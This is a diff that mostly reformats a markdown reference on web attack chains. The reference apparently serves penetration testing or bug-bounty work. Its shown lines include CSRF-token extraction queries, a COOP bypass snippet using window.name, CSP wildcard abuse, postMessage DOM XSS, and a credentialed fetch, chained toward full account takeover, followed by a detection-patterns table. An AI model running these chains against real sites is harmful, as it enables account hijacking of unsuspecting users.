@@ -16,7 +16,7 @@ CSRF protection ineffective when XSS present on same origin — CSRF tokens in p
 ```
 
 | Pattern | DOM Query |
-| ---|---|
+| --- | --- |
 | Hidden input | `document.querySelector('input[name*="csrf"]').value` |
 | Meta tag | `document.querySelector('meta[name*="csrf"]').content` |
 | Cookie (JS-readable) | `document.cookie.match(/csrf=([^;]+)/)[1]` |
@@ -136,6 +136,7 @@ setTimeout(function(){
 ## Chain 4: Zero-Click — COOP Bypass + postMessage Origin Bypass + CSP Wildcard Bypass + DOM XSS + CORS Escalation
 
 **Chain summary:**
+
 ```
 COOP bypass (Android WebView window.name) → Third-party iframe hijack → CSP wildcard bypass (malicious script host) → DOM XSS (postMessage origin trust) → CORS escalation (sibling domain) → CSRF token extraction → Email/phone change → Full ATO
 ```
@@ -143,10 +144,12 @@ COOP bypass (Android WebView window.name) → Third-party iframe hijack → CSP 
 ### Step 1: COOP Bypass via `window.name` Reuse (Android WebView)
 
 Pages with `Cross-Origin-Opener-Policy: same-origin-allow-popups` sever `window.opener`. Bypass in Android WebView:
+
 ```javascript
 window.name = "test";
 window.open("https://target.example.com/help/", "test");
 ```
+
 Current window becomes its own opener, satisfying `window.opener` check in vulnerable script.
 
 ### Step 3: CSP Bypass via Wildcard Domains
@@ -154,6 +157,7 @@ Current window becomes its own opener, satisfying `window.opener` check in vulne
 ```
 script-src: ... *.third-party-analytics.com *.advertising-network.net ...
 ```
+
 Any subdomain takeover or file upload on CSP-allowed wildcard domain = valid script execution context.
 
 ### Step 4: DOM XSS via Unvalidated postMessage Origin
@@ -207,7 +211,7 @@ fetch("https://app.example.com/account/settings", {credentials: 'include'})
 ### Detection Patterns
 
 | Indicator | What to Check |
-| -----------|--------------|
+| ----------- | -------------- |
 | `postMessage` listener without origin validation | Is `event.origin` validated against allowlist? |
 | Dynamic script loading from message data | Is `event.origin`/`event.data` used in script `src`? |
 | COOP bypass via `window.name` | `window.name` assignment + `window.open` with same name |
